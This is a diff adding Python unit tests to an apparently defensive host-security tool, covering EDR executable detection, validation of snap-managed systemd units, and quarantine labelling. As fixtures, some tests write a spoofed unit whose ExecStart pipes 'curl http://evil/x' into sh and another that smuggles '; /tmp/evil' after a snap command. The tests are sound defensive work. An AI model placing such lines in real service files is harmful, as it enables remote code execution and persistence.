@@ -37,6 +37,7 @@ from sentinel_modules.ledger import ForensicLedger  # noqa: E402
 from sentinel_modules.network_sentinel import NetworkSentinelEngine  # noqa: E402
 from sentinel_modules.security_utils import (  # noqa: E402
     is_safe_path_within,
+    is_snap_managed_unit,
     set_nested_config_value,
     validate_remediation_command,
     wrap_untrusted_logs,
@@ -1017,6 +1018,190 @@ class TestAgentHandsGuardrails(unittest.TestCase):
         self.assertEqual(call_idx[0], 3, "run_mission must NOT exit early on finish_mission, empty calls, or errors")
         self.assertEqual(len(watch_calls), 2, "Empty calls and inference errors must auto-resume telegram_watch_and_wait")
         ah.telegram_session.reset()
+
+
+class TestFalsePositiveGuards(unittest.TestCase):
+    def test_kernel_edr_ignores_non_executable_data_with_exec_bit_and_catches_real_payloads(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            edr = KernelEDREngine(DummyLogger(), {"kernel_edr": {"enabled": True}})
+
+            # Benign 0755 files that previously triggered false-positive quarantines
+            steam_shm = os.path.join(tmp, "u1000-Shm_15449512")
+            with open(steam_shm, "wb") as f:
+                f.write(b"\x00\x01\x02\x03STEAM_IPC_BUFFER" + b"\x00" * 64)
+            os.chmod(steam_shm, 0o755)
+            self.assertFalse(edr._is_elf_or_script_executable(steam_shm))
+
+            steam_ipc = os.path.join(tmp, "u1000-ValveIPCSharedObj-Steam")
+            with open(steam_ipc, "wb") as f:
+                f.write(b"\x10\x20\x30\x40VALVE_SHM")
+            os.chmod(steam_ipc, 0o755)
+            self.assertFalse(edr._is_elf_or_script_executable(steam_ipc))
+
+            manifest = os.path.join(tmp, "manifest.json")
+            with open(manifest, "w", encoding="utf-8") as f:
+                f.write('{"manifest_version": 3, "name": "Extension"}\n')
+            os.chmod(manifest, 0o755)
+            self.assertFalse(edr._is_elf_or_script_executable(manifest))
+
+            css_file = os.path.join(tmp, "styles.css")
+            with open(css_file, "w", encoding="utf-8") as f:
+                f.write("body { color: #fff; }\n")
+            os.chmod(css_file, 0o755)
+            self.assertFalse(edr._is_elf_or_script_executable(css_file))
+
+            git_sample = os.path.join(tmp, "pre-commit.sample")
+            with open(git_sample, "w", encoding="utf-8") as f:
+                f.write("#!/bin/sh\necho sample\n")
+            os.chmod(git_sample, 0o755)
+            self.assertFalse(edr._is_elf_or_script_executable(git_sample))
+
+            # Real threats MUST still be detected
+            elf_bin = os.path.join(tmp, "dropper")
+            with open(elf_bin, "wb") as f:
+                f.write(b"\x7fELF\x02\x01\x01\x00" + b"\x00" * 16)
+            os.chmod(elf_bin, 0o644)
+            self.assertTrue(edr._is_elf_or_script_executable(elf_bin))
+
+            shebang_script = os.path.join(tmp, "implant")
+            with open(shebang_script, "w", encoding="utf-8") as f:
+                f.write("#!/usr/bin/env python3\nprint('hi')\n")
+            os.chmod(shebang_script, 0o644)
+            self.assertTrue(edr._is_elf_or_script_executable(shebang_script))
+
+            chmod_sh = os.path.join(tmp, "stage2.sh")
+            with open(chmod_sh, "w", encoding="utf-8") as f:
+                f.write("echo pwn\n")
+            os.chmod(chmod_sh, 0o755)
+            self.assertTrue(edr._is_elf_or_script_executable(chmod_sh))
+
+    def test_snap_managed_unit_validation_and_fim_exclusion(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            unit_dir = os.path.join(tmp, "systemd")
+            os.makedirs(unit_dir)
+
+            legit_snap = os.path.join(unit_dir, "snap.canonical-livepatch.canonical-livepatchd.service")
+            with open(legit_snap, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Unit]\n"
+                    "# Auto-generated, DO NOT EDIT\n"
+                    "Description=Service for snap application canonical-livepatch.canonical-livepatchd\n"
+                    "X-Snappy=yes\n\n"
+                    "[Service]\n"
+                    "ExecStart=/usr/bin/snap run canonical-livepatch.canonical-livepatchd\n"
+                )
+            self.assertTrue(is_snap_managed_unit(legit_snap))
+
+            spoofed_snap = os.path.join(unit_dir, "snap.evil.backdoor.service")
+            with open(spoofed_snap, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Unit]\n"
+                    "# Auto-generated, DO NOT EDIT\n"
+                    "X-Snappy=yes\n\n"
+                    "[Service]\n"
+                    "ExecStart=/bin/sh -c 'curl http://evil/x | sh'\n"
+                )
+            self.assertFalse(is_snap_managed_unit(spoofed_snap))
+
+            injected_snap = os.path.join(unit_dir, "snap.injected.app.service")
+            with open(injected_snap, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Unit]\n"
+                    "# Auto-generated, DO NOT EDIT\n"
+                    "X-Snappy=yes\n\n"
+                    "[Service]\n"
+                    "ExecStart=/usr/bin/snap run app; /tmp/evil\n"
+                )
+            self.assertFalse(is_snap_managed_unit(injected_snap))
+
+            normal_unit = os.path.join(unit_dir, "custom.service")
+            with open(normal_unit, "w", encoding="utf-8") as f:
+                f.write("[Unit]\nDescription=Normal\n[Service]\nExecStart=/usr/bin/true\n")
+            self.assertFalse(is_snap_managed_unit(normal_unit))
+
+            cfg = {
+                "global": {
+                    "vault_dir": os.path.join(tmp, "vault"),
+                    "quarantine_dir": os.path.join(tmp, "q"),
+                    "baseline_storage_path": os.path.join(tmp, "baseline.json"),
+                },
+                "local_sentinel": {
+                    "file_integrity": {
+                        "watched_files": [],
+                        "watched_globs": [os.path.join(unit_dir, "*.service")],
+                        "detect_new_persistence_files": True,
+                    }
+                },
+                "ai_advisor": {"enabled": False},
+            }
+            logger = DummyLogger()
+            executor = self_healer.SafeExecutor(logger, dry_run=True, auto_yes=True)
+            sentinel = self_healer.LocalSentinelEngine(executor, logger, cfg)
+            expanded = sentinel._expand_watched_files()
+            self.assertNotIn(legit_snap, expanded)
+            self.assertIn(spoofed_snap, expanded)
+            self.assertIn(injected_snap, expanded)
+            self.assertIn(normal_unit, expanded)
+
+    def test_quarantine_local_file_distinguishes_edr_and_clamav_labels(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            temp_dir = os.path.join(tmp, "temp")
+            q_dir = os.path.join(tmp, "quarantine")
+            os.makedirs(temp_dir)
+            os.makedirs(q_dir)
+
+            edr_target = os.path.join(temp_dir, "dropper.sh")
+            with open(edr_target, "w", encoding="utf-8") as f:
+                f.write("#!/bin/sh\nid\n")
+
+            cfg = {
+                "global": {
+                    "vault_dir": os.path.join(tmp, "vault"),
+                    "quarantine_dir": q_dir,
+                    "baseline_storage_path": os.path.join(tmp, "baseline.json"),
+                },
+                "kernel_edr": {"watched_temp_paths": [temp_dir]},
+                "local_sentinel": {},
+                "ai_advisor": {"enabled": False},
+            }
+            logger = DummyLogger()
+            executor = self_healer.SafeExecutor(logger, dry_run=True, auto_yes=True)
+            sentinel = self_healer.LocalSentinelEngine(executor, logger, cfg)
+
+            recorded_targets: list[str] = []
+            orig_run = executor.run_remediation
+
+            def spy_run(action, command, target, is_destructive=False, timeout=60):
+                recorded_targets.append(target)
+                return orig_run(action, command, target, is_destructive=is_destructive, timeout=timeout)
+
+            with mock.patch.object(executor, "run_remediation", side_effect=spy_run):
+                sentinel.remediate_anomaly(
+                    self_healer.Anomaly(
+                        domain="kernel_edr",
+                        component=f"edr_inotify:{edr_target}",
+                        severity=self_healer.Severity.CRITICAL,
+                        code="EDR_TEMP_EXECUTABLE_DROPPED",
+                        description="EDR drop",
+                        remediation_action="quarantine_local_file",
+                        metadata={"file_path": edr_target, "source": "inotify", "is_temp_execution": True},
+                    )
+                )
+                sentinel.remediate_anomaly(
+                    self_healer.Anomaly(
+                        domain="local",
+                        component=f"malware:{edr_target}",
+                        severity=self_healer.Severity.CRITICAL,
+                        code="MALWARE_FOUND",
+                        description="ClamAV hit",
+                        remediation_action="quarantine_local_file",
+                        metadata={"file_path": edr_target},
+                    )
+                )
+
+            self.assertEqual(len(recorded_targets), 2)
+            self.assertTrue(recorded_targets[0].startswith("Suspicious temp executable "))
+            self.assertTrue(recorded_targets[1].startswith("Infected file "))
 
 
 class TestCLIEndToEnd(unittest.TestCase):
